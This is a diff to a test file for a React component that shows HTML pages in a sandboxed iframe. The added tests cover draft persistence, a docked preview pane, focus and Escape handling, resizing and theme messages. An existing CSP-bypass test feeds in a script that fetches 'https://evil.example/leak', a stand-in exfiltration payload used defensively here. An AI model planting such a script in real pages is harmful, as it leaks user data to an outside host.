@@ -11,7 +11,7 @@ import { fileURLToPath } from "node:url";
 const channels = [];
 globalThis.MessageChannel = class extends MessageChannel { constructor() { super(); channels.push(this); } };
 const window = domWindow(new Window({ url: 'https://page-card.test/', settings: { navigation: { disableChildFrameNavigation: true } } }));
-for (const key of ['window', 'document', 'navigator', 'HTMLElement', 'Element', 'Node', 'Event', 'MouseEvent', 'KeyboardEvent', 'localStorage', 'requestAnimationFrame', 'cancelAnimationFrame']) Object.defineProperty(globalThis, key, { configurable: true, value: window[key] });
+for (const key of ['window', 'getComputedStyle', 'document', 'navigator', 'HTMLElement', 'Element', 'Node', 'Event', 'MouseEvent', 'KeyboardEvent', 'localStorage', 'requestAnimationFrame', 'cancelAnimationFrame']) Object.defineProperty(globalThis, key, { configurable: true, value: window[key] });
 globalThis.IS_REACT_ACT_ENVIRONMENT = true;
 const cardStyle = document.createElement('style');
 cardStyle.textContent = await readFile(new URL('../src/components/PageCard.css', import.meta.url), 'utf8');
@@ -20,10 +20,10 @@ const directory = await mkdtemp(join(tmpdir(), 'bot-page-card-'));
 const source = fileURLToPath(new URL('../src/', import.meta.url));
 const bundle = await buildOnce({ configFile: false, logLevel: 'silent', define: { 'process.env.NODE_ENV': '"development"' }, ssr: { noExternal: true },
   plugins: [{ name: 'page-card-test', resolveId: id => id.endsWith('virtual:page-card-test') ? '\0page-card-test' : undefined,
-    load: id => id === '\0page-card-test' ? `export { createElement, act } from 'react'; export { createRoot } from 'react-dom/client'; export { PageCard } from ${JSON.stringify(`${source}components/Cards.tsx`)}; export { t3 } from ${JSON.stringify(`${source}lib/t3.ts`)};` : undefined }],
+    load: id => id === '\0page-card-test' ? `export { createElement, act } from 'react'; export { createRoot } from 'react-dom/client'; export { ArtifactHost } from ${JSON.stringify(`${source}components/ArtifactHost.tsx`)}; export { PageCard } from ${JSON.stringify(`${source}components/Cards.tsx`)}; export { t3 } from ${JSON.stringify(`${source}lib/t3.ts`)}; export { canonicalHostPath } from ${JSON.stringify(`${source}lib/workspaceLinks.ts`)};` : undefined }],
   build: { ssr: 'virtual:page-card-test', write: false, rollupOptions: { output: { entryFileNames: 'entry.mjs', chunkFileNames: '[name]-[hash].mjs' } } } });
 for (const output of bundle.output) { const path = join(directory, output.fileName); await mkdir(dirname(path), { recursive: true }); await writeFile(path, output.type === 'chunk' ? output.code : output.source); }
-const { createElement: h, act, createRoot, PageCard, t3 } = await import(pathToFileURL(join(directory, 'entry.mjs')).href);
+const { createElement: h, act, createRoot, ArtifactHost, PageCard, t3, canonicalHostPath } = await import(pathToFileURL(join(directory, 'entry.mjs')).href);
 const entry = { kind: 'page', id: 'counter-item', attachmentId: 'counter-file', title: 'Sample counter card', heights: [], height: 480 };
 const html = '<!doctype html><html><head><title>Counter</title></head><body><h1>Counter</h1><button onclick="this.textContent=Number(this.textContent)+1">0</button></body></html>';
 const flush = () => new Promise(resolve => setImmediate(resolve));
@@ -187,6 +187,28 @@ test('an open viewer keeps its page until Reload and retains a failed draft', as
   assert.ok(!dialog.querySelector('.resource-composer [role="alert"]'), 'the alert clears on the next send');
 });
 
+test('an unsent draft on a Windows page survives a revision that changes only case and slashes', async () => {
+  const show = async value => settle(() => root.render(h(PageCard, { entry: value, threadId: 'thread', onAsk: async () => {} })));
+  const type = async text => {
+    const textarea = document.querySelector('dialog').querySelector('textarea');
+    await settle(() => { Object.getOwnPropertyDescriptor(window.HTMLTextAreaElement.prototype, 'value').set.call(textarea, text); textarea.dispatchEvent(new window.Event('input', { bubbles: true })); });
+  };
+  const close = async () => click(document.querySelector('dialog button[aria-label="Close page"]'));
+  const draft = () => document.querySelector('dialog').querySelector('textarea').value;
+  const original = { ...entry, artifactPath: canonicalHostPath('C:\\Work\\Report.html') };
+  const revised = { ...entry, attachmentId: 'revision-2', artifactPath: canonicalHostPath('c:/work/report.html') };
+  assert.notEqual(revised.artifactPath, original.artifactPath, 'the revision is spelled differently');
+  await show(original); await click(openButton()); await type('Please revise'); await close();
+  await show(revised); await click(openButton());
+  assert.equal(draft(), 'Please revise', 'the draft follows the file, not its spelling');
+  await close(); await settle(() => root.unmount());
+  root = createRoot(host); await show(revised); await click(openButton());
+  assert.equal(draft(), 'Please revise', 'a remounted card finds the same draft');
+  await close(); await show({ ...entry, attachmentId: 'other', artifactPath: canonicalHostPath('C:\\Work\\Other.html') }); await click(openButton());
+  assert.equal(draft(), '', 'another file keeps its own draft');
+  await type(''); await close(); await show(original); await click(openButton()); await type(''); await close();
+});
+
 test('Page CSP cannot be bypassed by a commented-out head tag or existing theme style', async () => {
   response = () => new Response('<!-- <head> --><script>fetch("https://evil.example/leak")</script>');
   await render({ ...entry, attachmentId: 'comment-bypass' });
@@ -198,4 +220,126 @@ test('Page CSP cannot be bypassed by a commented-out head tag or existing theme 
   await render({ ...entry, attachmentId: 'existing-theme' });
   assert.match(host.querySelector('iframe').srcdoc, /^<!doctype html><html><head><meta http-equiv="Content-Security-Policy" content="default-src 'none';/);
   assert.doesNotMatch(host.querySelector('iframe').srcdoc, /<style id="t3-theme">old<\/style>/);
+});
+
+async function openDock() {
+  await click(host.querySelector('[aria-label="Open beside chat"]'));
+  for (let i = 0; i < 200 && !host.querySelector('aside iframe'); i++) {
+    await act(async () => new Promise<void>(resolve => setTimeout(resolve, 10)));
+  }
+  assert.ok(host.querySelector('aside iframe'));
+}
+
+test('dock keeps chat mounted and waits for consent before replacing an interactive page', async () => {
+  const show = (attachmentId: string) => settle(() => root.render(h(ArtifactHost, { narrow: false, threadId: 'chat' },
+    h('textarea', { defaultValue: 'draft' }), h(PageCard, { entry: { ...entry, attachmentId } }))));
+  await show('first');
+  const draft = host.querySelector('textarea');
+  await openDock();
+  const frame = () => host.querySelector('aside iframe');
+  assert.equal(frame().getAttribute('sandbox'), 'allow-scripts');
+  assert.equal(host.querySelector('textarea'), draft);
+  assert.ok(!document.querySelector('[role=dialog]'));
+  response = () => new Response('<p>Revision two</p>');
+  await show('second');
+  assert.doesNotMatch(frame().srcdoc, /Revision two/);
+  await click(host.querySelector('.preview-update'));
+  assert.match(frame().srcdoc, /Revision two/);
+  await click(host.querySelector('[aria-label="Close preview"]'));
+  assert.ok(!frame());
+  assert.equal(host.querySelector('textarea'), draft);
+});
+
+test('the docked preview takes focus, closes on Escape, and returns focus to its opener', async () => {
+  await settle(() => root.render(h(ArtifactHost, { narrow: false, threadId: 'focus' }, h(PageCard, { entry }))));
+  const trigger = host.querySelector('[aria-label="Open beside chat"]');
+  trigger.focus();
+  await openDock();
+  await act(async () => new Promise<void>(resolve => setTimeout(resolve, 20)));
+  const panel = host.querySelector('aside[aria-label="File preview"]');
+  assert.equal(document.activeElement, panel);
+  await settle(() => panel.dispatchEvent(new KeyboardEvent('keydown', { bubbles: true, key: 'Escape' })));
+  assert.ok(!host.querySelector('aside'));
+  await act(async () => new Promise<void>(resolve => setTimeout(resolve, 50)));
+  assert.equal(document.activeElement, host.querySelector('[aria-label="Open beside chat"]'));
+});
+
+test('the preview remembers its own width, switches to a sheet, and clears on thread change', async () => {
+  const show = (narrow: boolean, threadId = 'a') => settle(() => root.render(h(ArtifactHost, { narrow, threadId }, h(PageCard, { entry }))));
+  const edge = () => host.querySelector('[aria-label="Resize preview"]');
+  await show(false);
+  await openDock();
+  const width = Number(edge().getAttribute('aria-valuenow'));
+  await settle(() => edge().dispatchEvent(new KeyboardEvent('keydown', { bubbles: true, key: 'ArrowRight' })));
+  await click(host.querySelector('[aria-label="Close preview"]'));
+  await openDock();
+  assert.equal(Number(edge().getAttribute('aria-valuenow')), width - 16);
+  await show(true);
+  assert.ok(!edge());
+  assert.ok(document.querySelector('[role=dialog] iframe'));
+  await click(document.querySelector('[role=dialog] [aria-label=Close]'));
+  assert.ok(!document.querySelector('[role=dialog]'));
+  await show(false);
+  await openDock();
+  await show(false, 'b');
+  assert.ok(!host.querySelector('aside'));
+});
+
+test('a docked page keeps its frame, and what was typed in it, through a resize and a theme switch', async () => {
+  const entryWithInput = { ...entry, attachmentId: 'form' };
+  response = () => new Response('<input id="name">');
+  const show = (narrow: boolean) => settle(() => root.render(h(ArtifactHost, { narrow, threadId: 'form' }, h(PageCard, { entry: entryWithInput }))));
+  const settleObservers = () => act(async () => new Promise<void>(resolve => setTimeout(resolve, 10)));
+  await show(false);
+  await openDock();
+  await settleObservers();
+  const frame = host.querySelector('aside iframe');
+  const srcdoc = frame.srcdoc;
+  // Nodes are compared as booleans: a failing assert on a happy-dom node takes minutes to print.
+  // A browser reloads a frame that leaves the document, moves in it, or gets a new srcdoc.
+  const reloads = [];
+  const watcher = new window.MutationObserver(records => reloads.push(...records.filter(record =>
+    record.type === 'attributes' ? record.target === frame : [...record.addedNodes, ...record.removedNodes].some(node => node.contains(frame)))));
+  watcher.observe(document.body, { subtree: true, childList: true, attributes: true, attributeFilter: ['src', 'srcdoc', 'sandbox'] });
+  const posted = [];
+  Object.defineProperty(frame, 'contentWindow', { configurable: true, value: { postMessage: (message, origin) => posted.push({ message, origin }) } });
+  try {
+    await show(true);
+    const dialog = document.querySelector('[role=dialog]');
+    assert.equal(dialog.getAttribute('aria-modal'), 'true');
+    assert.ok(dialog.hasAttribute('data-bot-modal'));
+    assert.equal(document.getElementById(dialog.getAttribute('aria-labelledby')).textContent, entry.title);
+    assert.ok(dialog.querySelector('iframe') === frame, 'the sheet shows the same frame');
+
+    await settleObservers();
+    assert.deepEqual(posted, [], 'no load, no message');
+    document.documentElement.classList.add('dark');
+    await settleObservers();
+    assert.equal(posted.length, 1, 'the page is told about the theme instead');
+    assert.equal(posted[0].message.type, 'bot-workspace-theme');
+    assert.match(posted[0].message.css, /color-scheme:dark/);
+
+    await show(false);
+    assert.ok(!document.querySelector('[role=dialog]'));
+    assert.ok(host.querySelector('aside[aria-label="File preview"] iframe') === frame, 'and so does the panel, back beside the chat');
+    await settleObservers();
+    assert.deepEqual(reloads.map(record => record.type), []);
+    assert.equal(frame.srcdoc, srcdoc);
+    assert.equal(frame.getAttribute('sandbox'), 'allow-scripts');
+    assert.match(frame.srcdoc, /^<!doctype html><html><head><meta http-equiv="Content-Security-Policy"/);
+  } finally {
+    watcher.disconnect();
+    document.documentElement.classList.remove('dark');
+  }
+});
+
+test('the sheet a docked page becomes closes on Escape', async () => {
+  const show = (narrow: boolean) => settle(() => root.render(h(ArtifactHost, { narrow, threadId: 'escape' }, h(PageCard, { entry }))));
+  await show(false);
+  await openDock();
+  await show(true);
+  assert.ok(document.querySelector('[role=dialog] iframe'));
+  await settle(() => document.body.dispatchEvent(new KeyboardEvent('keydown', { bubbles: true, cancelable: true, key: 'Escape' })));
+  assert.ok(!document.querySelector('[role=dialog]'));
+  assert.ok(!host.querySelector('aside'));
 });
